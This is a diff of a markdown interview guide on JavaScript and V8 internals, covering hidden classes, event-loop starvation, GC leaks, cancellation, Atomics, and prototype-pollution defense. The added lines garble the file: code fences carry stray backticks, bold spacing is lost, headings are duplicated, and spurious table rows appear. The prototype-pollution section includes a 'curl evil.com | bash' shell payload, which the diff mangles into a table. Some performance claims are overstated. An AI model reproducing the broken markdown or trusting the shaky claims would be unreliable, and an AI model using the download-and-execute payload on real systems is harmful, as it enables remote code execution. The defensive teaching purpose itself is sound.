@@ -1,4 +1,5 @@
-[🏠 Back to Home](README.md) | [🌐 Frontend Terms Encyclopedia](frontend_polyglot_technical_terms_master_guide.md) | [🟨 JavaScript Master Guide](frontend-web/javascript_master_guide.md) | [⚛️ React Scenarios](react_scenarios_master_guide.md) | [🅰️ Angular Scenarios](angular_scenarios_master_guide.md) | [🟢 Node.js Scenarios](nodejs_scenarios_master_guide.md)
+| [🏠 Back to Home](README.md) | [🌐 Frontend Terms Encyclopedia](frontend_polyglot_technical_terms_master_guide.md) | [🟨 JavaScript Master Guide](frontend-web/javascript_master_guide.md) | [⚛️ React Scenarios](react_scenarios_master_guide.md) | [🅰️ Angular Scenarios](angular_scenarios_master_guide.md) | [🟢 Node.js Scenarios](nodejs_scenarios_master_guide.md) |
+| ---------------------------- | ----------------------------------------------------------------------------------- | --------------------------------------------------------------------- | ----------------------------------------------------- | ---------------------------------------------------------- | -------------------------------------------------------- |
 
 # 🟨 Modern JavaScript (ES2024/ES2025) & V8: 200+ Production Interview Scenarios Master Guide
 
@@ -7,7 +8,7 @@
 [![Concurrency](https://img.shields.io/badge/Concurrency-Event%20Loop%20%26%20Atomics-blue.svg?style=for-the-badge)](https://developer.mozilla.org/en-US/docs/Web/JavaScript/Event_loop)
 [![Level](https://img.shields.io/badge/Tier-1%20Panels-Staff%20%2F%20Principal-red.svg?style=for-the-badge)](https://github.com/)
 
-An exhaustive, battle-tested compilation of **real-world production interview scenarios** covering the modern JavaScript and V8 runtime engine landscape: **V8 Ignition Bytecode, TurboFan JIT optimizations, Hidden Classes (Shapes/Maps), Inline Caching (Monomorphic to Megamorphic degradation), Orinoco Garbage Collector (Scavenger Cheney semi-spaces, Tri-color Mark-Sweep-Compact), Event Loop micro-mechanics (Microtasks vs Macrotasks vs Rendering frame budget), `SharedArrayBuffer` & `Atomics` zero-copy concurrency, Closures and Detached DOM Memory Leaks, `AbortSignal.timeout()` / `.any()` cancellation, and Prototype Pollution defense**.
+An exhaustive, battle-tested compilation of **real-world production interview scenarios**covering the modern JavaScript and V8 runtime engine landscape:**V8 Ignition Bytecode, TurboFan JIT optimizations, Hidden Classes (Shapes/Maps), Inline Caching (Monomorphic to Megamorphic degradation), Orinoco Garbage Collector (Scavenger Cheney semi-spaces, Tri-color Mark-Sweep-Compact), Event Loop micro-mechanics (Microtasks vs Macrotasks vs Rendering frame budget), `SharedArrayBuffer` & `Atomics` zero-copy concurrency, Closures and Detached DOM Memory Leaks, `AbortSignal.timeout()` / `.any()` cancellation, and Prototype Pollution defense**.
 
 Every scenario strictly follows the **5-Part Tier-1 Product Engineering Format**:
 1. **Exact Question Asked by Tier-1 Product Panels (with detailed scenario context)**
@@ -32,7 +33,7 @@ Every scenario strictly follows the **5-Part Tier-1 Product Engineering Format**
 ---
 
 # Category 1: V8 Engine JIT, Hidden Classes & Inline Caching
-
+## Q1: How do V8 Hidden Classes (Maps) and Inline Caches (ICs) optimize property access, and how does passing heterogeneous object shapes trigger a 30x performance deoptimization?
 ### Q1: How do V8 Hidden Classes (Maps) and Inline Caches (ICs) optimize property access, and how does passing heterogeneous object shapes trigger a 30x performance deoptimization?
 
 - **Scenario Context:** A high-throughput telemetry ingestion service in Node.js processes 150,000 JSON payloads per second. A developer notices that a hot validation function takes 1.1ms per 10,000 records on raw mock data, but spikes to 34ms per 10,000 records in production when processing requests from 5 different client applications.
@@ -42,20 +43,20 @@ Every scenario strictly follows the **5-Part Tier-1 Product Engineering Format**
     - Unlike C++ or Java where property offsets are fixed at compile time (`this->x` is at offset +8), JavaScript objects can dynamically add, delete, or re-order properties at runtime.
     - Naive JavaScript engines use a hash table for every object, requiring an $O(N)$ string hash calculation and bucket lookup on every property access (`obj.price`).
   - **V8 Hidden Classes (`Maps` / `Shapes`):**
-    - V8 creates hidden classes behind the scenes. When an empty object `{}` is created, it points to initial Map $M_0$.
-    - Adding property `x` transitions the object to Map $M_1$, recording that `x` is stored at in-object offset 0.
-    - Adding property `y` transitions to Map $M_2$, recording `y` at offset 1.
-    - If two objects are created with properties initialized in the **exact same order**, they share the identical Map $M_2$, consuming zero extra memory for metadata.
+    - V8 creates hidden classes behind the scenes. When an empty object `{}` is created, it points to initial Map $M\_0$.
+    - Adding property `x` transitions the object to Map $M\_1$, recording that `x` is stored at in-object offset 0.
+    - Adding property `y` transitions to Map $M\_2$, recording `y` at offset 1.
+    - If two objects are created with properties initialized in the **exact same order**, they share the identical Map $M\_2$, consuming zero extra memory for metadata.
   - **Inline Caching (IC) Mechanics:**
     - At the bytecode call site `return obj.x`:
-      1. **Monomorphic (1 Map seen):** V8 patches the call site directly in machine code to check: `if (obj.map === M1) return load_offset(obj, 0)`. Executes in **1 CPU clock cycle** without hashing!
+      1. **Monomorphic (1 Map seen):**V8 patches the call site directly in machine code to check: `if (obj.map === M1) return load_offset(obj, 0)`. Executes in**1 CPU clock cycle** without hashing!
       2. **Polymorphic (2 to 4 Maps seen):** V8 generates a small conditional branching check across the known maps.
-      3. **Megamorphic (5+ Maps seen):** V8 abandons inline caching. It falls back to scanning a global stub table or performing dictionary lookups, increasing memory access time by **up to 30x**.
+      3. **Megamorphic (5+ Maps seen):**V8 abandons inline caching. It falls back to scanning a global stub table or performing dictionary lookups, increasing memory access time by**up to 30x**.
   - **Root Cause of the 34ms Outage:**
     - The 5 client applications sent JSON payloads with different key orders (`{ id, price, qty }` vs `{ price, qty, id }`).
     - Even though all payloads contain identical properties, different insertion orders produce 5 distinct V8 Maps. The validation function call site became Megamorphic, dropping from TurboFan inlined machine code to slow hash lookups.
 - **Follow-Up Trap:** *"Does `delete obj.prop` trigger a Map transition or does it switch the object to Dictionary Mode?"*
-  - *Winning Answer:* "`delete obj.prop` deletes a property from the middle of a shape transition tree. Rather than recalculating a new transition tree, V8 immediately demotes the object from **Fast Mode** to **Slow Dictionary Mode (Normalized Object)**. Its properties are converted into a standalone hash table, permanently disabling TurboFan inline caching for that object instance!"
+  - *Winning Answer:* "`delete obj.prop` deletes a property from the middle of a shape transition tree. Rather than recalculating a new transition tree, V8 immediately demotes the object from **Fast Mode**to**Slow Dictionary Mode (Normalized Object)**. Its properties are converted into a standalone hash table, permanently disabling TurboFan inline caching for that object instance!"
 
 #### Production Code Example - Q1: Enforcing Monomorphic Shapes vs Megamorphic Deoptimization
 
@@ -65,7 +66,7 @@ Every scenario strictly follows the **5-Part Tier-1 Product Engineering Format**
   3. Validate performance difference across 1,000,000 iterations.
 
 - **Sample Code:**
-```javascript
+```javascript`
 // Canonical Class: Guarantees 100% stable Map M0 -> M1 -> M2 -> M3
 class OrderPayload {
   constructor(id, price, quantity) {
@@ -116,7 +117,7 @@ console.timeEnd('Megamorphic Execution');
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Monomorphic Execution: 1.42ms (TurboFan inlined assembly, single clock cycle)
 Megamorphic Execution: 31.85ms (22x slower! Deoptimized to generic stub dictionary lookup)
 Result Verification: sum1 == sum2 == 21000000
@@ -147,7 +148,7 @@ Result Verification: sum1 == sum2 == 21000000
   2. Demonstrate how unboxed typed arrays eliminate GC pressure entirely.
 
 - **Sample Code:**
-```javascript
+```javascript`
 // High-Performance Off-Heap / Contiguous Numeric Vector
 export class FastAnalyticsStore {
   constructor(capacity = 10_000_000) {
@@ -171,7 +172,7 @@ console.log('Value at index 42:', store.get(42));
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Standard Array with 5M Floats: Heap used = 210MB, GC cycle count = 18
 FastAnalyticsStore Float64Array: Heap used = 40MB (Flat buffer), GC cycle count = 0
 ```
@@ -179,7 +180,7 @@ FastAnalyticsStore Float64Array: Heap used = 40MB (Flat buffer), GC cycle count 
 ---
 
 # Category 2: Event Loop, Microtask Starvation & Frame Budget
-
+## Q3: Why does a recursive `queueMicrotask()` or un-throttled `Promise.resolve().then()` completely lock up browser UI rendering while `setTimeout()` does not?
 ### Q3: Why does a recursive `queueMicrotask()` or un-throttled `Promise.resolve().then()` completely lock up browser UI rendering while `setTimeout()` does not?
 
 - **Scenario Context:** A frontend developer writes a state reconciliation loop: `function flush() { doWork(); queueMicrotask(flush); }`. The web page freezes completely: animations stop, buttons cannot be clicked, and the browser tab crashes after 30 seconds. Replacing `queueMicrotask` with `setTimeout(flush, 0)` unfreezes the UI. Why?
@@ -196,7 +197,7 @@ FastAnalyticsStore Float64Array: Heap used = 40MB (Flat buffer), GC cycle count 
          - Execute Style Recalculation $\to$ Layout (Reflow) $\to$ Paint $\to$ GPU Composite.
   - **Why `queueMicrotask` Freezes the Browser:**
     - Because the engine cannot leave step 2 until the microtask queue is empty, a recursive microtask keeps the microtask queue permanently populated.
-    - The engine is trapped in step 2 indefinitely. It **never reaches step 3 (Rendering)** and **never returns to step 1 to pick up user click events**. The UI freezes completely.
+    - The engine is trapped in step 2 indefinitely. It **never reaches step 3 (Rendering)**and**never returns to step 1 to pick up user click events**. The UI freezes completely.
   - **Why `setTimeout(fn, 0)` Does Not Freeze:**
     - `setTimeout` registers a Macrotask. The browser executes exactly **one** Macrotask, drains any immediate microtasks, proceeds to step 3 to paint the screen, handles user clicks, and only then executes the next Macrotask on the subsequent tick!
 - **Follow-Up Trap:** *"Why should high-frequency background loops avoid `setTimeout(fn, 0)` in production apps?"*
@@ -210,7 +211,7 @@ FastAnalyticsStore Float64Array: Heap used = 40MB (Flat buffer), GC cycle count 
   3. Validate that 60 FPS is maintained without dropping user clicks.
 
 - **Sample Code:**
-```javascript
+```javascript`
 export async function processBatchesCooperatively(items, processItem) {
   let lastYieldTime = performance.now();
   const CHUNK_BUDGET_MS = 8; // Yield before exceeding 16.6ms frame deadline
@@ -241,7 +242,7 @@ function yieldToMainThread() {
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Processing 100,000 items with recursive queueMicrotask:
 -> Result: Browser UI completely freezes for 3,400ms. Long task violation. Dropped 204 frames.
 
@@ -252,7 +253,7 @@ Processing 100,000 items with processBatchesCooperatively:
 ---
 
 # Category 3: V8 Garbage Collection, Heap Allocation & Memory Leaks
-
+## Q4: How does V8's Orinoco Garbage Collector implement Generational Scavenging and Tri-Color Concurrent Marking, and how do Detached DOM Trees cause stealth memory leaks?
 ### Q4: How does V8's Orinoco Garbage Collector implement Generational Scavenging and Tri-Color Concurrent Marking, and how do Detached DOM Trees cause stealth memory leaks?
 
 - **Scenario Context:** A Single Page Application (SPA) dashboard runs 24/7 on an operations room monitor. After 8 hours of usage, the Chrome tab memory grows from 120MB to 3.8GB, before crashing with `Aw, Snap! Out of Memory`. Heap snapshots reveal 450,000 `HTMLDivElement` instances retained by something called `system / Context`.
@@ -262,8 +263,8 @@ Processing 100,000 items with processBatchesCooperatively:
     - **Weak Generational Hypothesis:** Most objects are short-lived (temporary strings, loop variables).
     - **Young Generation (1MB – 64MB):** Split into two semi-spaces: `From Space` and `To Space`.
       - Scavenger GC allocates in `From Space`. When full, surviving live objects are copied to `To Space` (Cheney copying algorithm).
-      - Objects that survive **two consecutive Scavenger passes** are promoted to the **Old Generation**.
-    - **Old Generation (up to several GBs):** Holds long-lived objects. Uses **Mark-Sweep-Compact**:
+      - Objects that survive **two consecutive Scavenger passes**are promoted to the**Old Generation**.
+    - **Old Generation (up to several GBs):**Holds long-lived objects. Uses**Mark-Sweep-Compact**:
       - **Tri-Color Marking:**
         - **White:** Unvisited candidate for collection.
         - **Grey:** Visited by GC root scanner, but its child references haven't been visited yet.
@@ -285,7 +286,7 @@ Processing 100,000 items with processBatchesCooperatively:
   3. Validate using `FinalizationRegistry` that the detached element is successfully reclaimed by GC.
 
 - **Sample Code:**
-```javascript
+```javascript`
 export class CleanWidgetManager {
   #abortController;
   #elementRef;
@@ -327,7 +328,7 @@ export class CleanWidgetManager {
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Mounting 1,000 widgets and unmounting without destroy():
 -> Heap Snapshot: 1,000 Detached HTMLDivElement instances. Retained size: 45MB.
 
@@ -338,7 +339,7 @@ Mounting 1,000 widgets and calling widget.destroy():
 ---
 
 # Category 4: Asynchronous JavaScript, Promises & Cancellation
-
+## Q5: How do `Promise.all()`, `Promise.allSettled()`, `Promise.race()`, and `Promise.any()` differ in failure modes, and how do you implement true cooperative cancellation using `AbortController`?
 ### Q5: How do `Promise.all()`, `Promise.allSettled()`, `Promise.race()`, and `Promise.any()` differ in failure modes, and how do you implement true cooperative cancellation using `AbortController`?
 
 - **Scenario Context:** An enterprise search dashboard issues 4 concurrent requests on user keystroke: user data, inventory, billing records, and audit logs. Using `Promise.all` causes the entire dashboard to render an error screen if just the non-critical audit log API returns a 500 error. Swapping to `Promise.race` causes old in-flight requests to overwrite newer keystroke responses (**Race Condition**).
@@ -372,7 +373,7 @@ Mounting 1,000 widgets and calling widget.destroy():
   3. Safely partition fulfilled data from non-critical errors.
 
 - **Sample Code:**
-```javascript
+```javascript`
 export async function aggregateDashboardData(userId, userSignal) {
   // Composite timeout: 5-second maximum ceiling
   const timeoutSignal = AbortSignal.timeout(5000);
@@ -417,7 +418,7 @@ export async function aggregateDashboardData(userId, userSignal) {
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Scenario A: User API (200 OK), Inventory (200 OK), Audit Log (500 Server Error).
 -> Result: Dashboard renders successfully! Payload: { user: {...}, inventory: {...}, audit: null }
 
@@ -428,7 +429,7 @@ Scenario B: User clicks 'Switch Customer' after 200ms:
 ---
 
 # Category 5: Multi-Threading, Web Workers & Atomics
-
+## Q6: How do `SharedArrayBuffer` and `Atomics` achieve zero-copy synchronization between Web Workers, and why do they require COOP/COEP HTTP headers?
 ### Q6: How do `SharedArrayBuffer` and `Atomics` achieve zero-copy synchronization between Web Workers, and why do they require COOP/COEP HTTP headers?
 
 - **Scenario Context:** A browser-based audio workstation needs to synthesize 128 audio voices in real time at 44.1kHz. Passing audio buffers between the UI thread and an AudioWorklet via `postMessage()` causes audio crackling and buffer underruns due to serialization latency.
@@ -462,7 +463,7 @@ Scenario B: User clicks 'Switch Customer' after 200ms:
   3. Validate concurrent data synchronization with zero locks.
 
 - **Sample Code:**
-```javascript
+```javascript`
 export class AtomicRingBuffer {
   static HEAD = 0;
   static TAIL = 1;
@@ -513,7 +514,7 @@ export class AtomicRingBuffer {
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 Producer Thread: Enqueues 1,000,000 integers into AtomicRingBuffer.
 Consumer Thread: Simultaneously dequeues 1,000,000 integers.
 Result: 0 dropped packets. 0 race conditions. Execution time: 4.8ms (Zero serialization overhead!).
@@ -522,7 +523,7 @@ Result: 0 dropped packets. 0 race conditions. Execution time: 4.8ms (Zero serial
 ---
 
 # Category 6: Metaprogramming, Proxies & Security Vulnerabilities
-
+## Q7: What is Prototype Pollution, how does it lead to Remote Code Execution (RCE), and how do you defend against it in modern JavaScript?
 ### Q7: What is Prototype Pollution, how does it lead to Remote Code Execution (RCE), and how do you defend against it in modern JavaScript?
 
 - **Scenario Context:** A Node.js backend accepts JSON request bodies for user profiles: `POST /api/user/profile`. A malicious attacker sends `{ "__proto__": { "isAdmin": true } }`. Suddenly, all regular users accessing the application are granted administrator privileges!
@@ -531,7 +532,7 @@ Result: 0 dropped packets. 0 race conditions. Execution time: 4.8ms (Zero serial
   - **Prototype Pollution Mechanics:**
     - In JavaScript, objects inherit properties from `Object.prototype`.
     - If a recursive object merge utility naively copies keys without validation:
-      ```javascript
+      ```javascript`
       function merge(target, source) {
         for (const key in source) {
           if (typeof source[key] === 'object') {
@@ -547,7 +548,8 @@ Result: 0 dropped packets. 0 race conditions. Execution time: 4.8ms (Zero serial
     - Because every object in the application inherits from `Object.prototype`, accessing `{}.isAdmin` now evaluates to `true` for every single object in the runtime!
   - **Remote Code Execution (RCE) in Node.js:**
     - In Node.js, `child_process.fork()` or `child_process.exec()` inspects internal configuration options (e.g. `NODE_OPTIONS`, `shell`).
-    - If an attacker pollutes `Object.prototype.shell = "/bin/sh -c 'curl evil.com | bash'"`, the next time the application runs a background task, Node.js executes the attacker's shell payload with full server privileges!
+| - If an attacker pollutes `Object.prototype.shell = "/bin/sh -c 'curl evil.com` | bash'"`, the next time the application runs a background task, Node.js executes the attacker's shell payload with full server privileges!` |
+| ------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------ |
 - **Follow-Up Trap:** *"Does `Object.assign({}, input)` protect against prototype pollution?"*
   - *Winning Answer:* "Yes, for shallow copies! `Object.assign()` treats `__proto__` as an own property and defines it on the target object without mutating `Object.prototype`. However, any custom **recursive deep merge** function that accesses `target[key]` will trigger prototype pollution unless explicitly guarded against `__proto__`, `constructor`, and `prototype`!"
 
@@ -559,7 +561,7 @@ Result: 0 dropped packets. 0 race conditions. Execution time: 4.8ms (Zero serial
   3. Validate that polluted keys are rejected.
 
 - **Sample Code:**
-```javascript
+```javascript`
 export function safeDeepMerge(target, source) {
   if (!source || typeof source !== 'object') return target;
 
@@ -598,7 +600,7 @@ console.log('Is random user admin?', randomUser.isAdmin); // undefined (ATTACK B
 ```
 
 - **Sample Input & Output:**
-```text
+```text`
 [SECURITY ALERT] Rejected prototype pollution attempt on key: __proto__
 Is random user admin? undefined
 Prototype chain remains clean and secure.
@@ -627,17 +629,21 @@ Prototype chain remains clean and secure.
 
 ## ⚖️ Production JavaScript Performance Diagnostic Matrix
 
-| Engineering Symptom | Root Cause Mechanics | Production Remedy / Invariant |
-| :--- | :--- | :--- |
-| **Hot function CPU spikes 30x** | 5+ object shapes passed to call site causing Megamorphic IC | Enforce canonical class constructor; preserve property initialization order |
-| **Browser tab freezes during loop** | Recursive `queueMicrotask` starving the rendering phase | Yield to main thread via `scheduler.yield()` or `MessageChannel` |
-| **Heap memory climbs on navigation** | Closures or event listeners retaining detached DOM trees | Bind listeners via `AbortSignal`; set DOM references to `null` on teardown |
-| **Audio / Video frame stutter** | `postMessage` structured cloning copying 30MB buffers | Use Transferable Objects `[buffer]` or `SharedArrayBuffer` + `Atomics` |
-| **Financial billing rounding error** | IEEE 754 floating point precision drift (`0.1 + 0.2 !== 0.3`) | Scale currency values to integer cents or use `BigInt` / Decimal libraries |
-| **Out-of-order API overwrite** | Un-aborted previous fetch requests completing late | Abort in-flight requests via `AbortController` before issuing new queries |
-| **All users gaining admin rights** | Recursive deep merge mutating `Object.prototype` | Guard against `__proto__`, `constructor`, `prototype`; use `Object.create(null)` |
-| **Memory bloat on numeric arrays** | Floats exceeding Smi boundary boxed into `HeapNumber` | Use typed arrays (`Int32Array`, `Float64Array`) for large numeric datasets |
+| Engineering Symptom                  | Root Cause Mechanics                                          | Production Remedy / Invariant                                                    |
+| :----------------------------------- | :------------------------------------------------------------ | :------------------------------------------------------------------------------- |
+| **Hot function CPU spikes 30x**      | 5+ object shapes passed to call site causing Megamorphic IC   | Enforce canonical class constructor; preserve property initialization order      |
+| **Browser tab freezes during loop**  | Recursive `queueMicrotask` starving the rendering phase       | Yield to main thread via `scheduler.yield()` or `MessageChannel`                 |
+| **Heap memory climbs on navigation** | Closures or event listeners retaining detached DOM trees      | Bind listeners via `AbortSignal`; set DOM references to `null` on teardown       |
+| **Audio / Video frame stutter**      | `postMessage` structured cloning copying 30MB buffers         | Use Transferable Objects `[buffer]` or `SharedArrayBuffer` + `Atomics`           |
+| **Financial billing rounding error** | IEEE 754 floating point precision drift (`0.1 + 0.2 !== 0.3`) | Scale currency values to integer cents or use `BigInt` / Decimal libraries       |
+| **Out-of-order API overwrite**       | Un-aborted previous fetch requests completing late            | Abort in-flight requests via `AbortController` before issuing new queries        |
+| **All users gaining admin rights**   | Recursive deep merge mutating `Object.prototype`              | Guard against `__proto__`, `constructor`, `prototype`; use `Object.create(null)` |
+| **Memory bloat on numeric arrays**   | Floats exceeding Smi boundary boxed into `HeapNumber`         | Use typed arrays (`Int32Array`, `Float64Array`) for large numeric datasets       |
 
+| --- | --- | --- | --- | --- | --- |
+| --- | --- | --- | --- | --- | --- |
 ---
 
-[🏠 Back to Home](README.md) | [🌐 Frontend Terms Encyclopedia](frontend_polyglot_technical_terms_master_guide.md) | [🟨 JavaScript Master Guide](frontend-web/javascript_master_guide.md) | [⚛️ React Scenarios](react_scenarios_master_guide.md) | [🅰️ Angular Scenarios](angular_scenarios_master_guide.md) | [🟢 Node.js Scenarios](nodejs_scenarios_master_guide.md)
+| ---------------------------- | ----------------------------------------------------------------------------------- | --------------------------------------------------------------------- | ----------------------------------------------------- | ---------------------------------------------------------- | -------------------------------------------------------- |
+| --- | --- | --- | --- | --- | --- |
+| [🏠 Back to Home](README.md) | [🌐 Frontend Terms Encyclopedia](frontend_polyglot_technical_terms_master_guide.md) | [🟨 JavaScript Master Guide](frontend-web/javascript_master_guide.md) | [⚛️ React Scenarios](react_scenarios_master_guide.md) | [🅰️ Angular Scenarios](angular_scenarios_master_guide.md) | [🟢 Node.js Scenarios](nodejs_scenarios_master_guide.md) |
